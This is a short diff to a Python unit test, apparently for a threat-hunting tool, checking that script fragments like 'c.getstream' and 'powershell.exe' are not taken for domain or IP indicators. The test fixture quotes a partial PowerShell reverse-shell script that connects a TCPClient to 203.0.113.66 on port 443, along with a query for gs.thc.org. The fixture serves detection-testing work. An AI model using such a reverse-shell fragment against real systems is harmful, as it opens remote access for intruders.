@@ -387,6 +387,7 @@ class Indicators(unittest.TestCase):
         from fletch.pursuit import _indicator_shaped
         q = ('ScriptBlock="$c=New-Object Net.Sockets.TCPClient(\'203.0.113.66\',443);$s=$c.GetStream();'
              '[text.encoding]::ASCII.GetString($b,0,$i)" query=gs.thc.org')
+        self.assertFalse(_indicator_shaped("powershell.exe", "domain", "Image=powershell.exe"))
         for tok, kind in (("c.getstream", "domain"), ("net.sockets.tcpclient", "domain"), ("::a", "ip"),
                           ("ascii.getstring", "domain")):
             self.assertFalse(_indicator_shaped(tok, kind, q), tok)
